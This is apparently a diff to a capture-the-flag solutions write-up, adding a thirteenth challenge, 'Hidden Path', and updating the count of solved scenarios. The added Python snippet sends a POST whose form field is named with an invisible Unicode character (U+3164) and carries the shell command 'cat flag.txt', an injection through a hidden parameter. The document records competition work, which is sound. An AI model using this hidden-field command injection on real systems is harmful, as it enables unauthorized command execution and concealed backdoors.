@@ -178,6 +178,16 @@ s.sendall((payload + "\n").encode())
 print(s.recv(4096).decode(errors="replace"))
 ```
 
+## 13. Hidden Path
+
+```python
+import requests
+hidden = "\u3164"
+r = requests.post("<base>/server_status",
+                  data={"choice": "6", hidden: "cat flag.txt"}, timeout=20)
+print(r.text)
+```
+
 ## Verification
 
-All twelve scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
+All thirteen scenarios were solved against the assigned arena instances and the flags were accepted by the CTF platform.
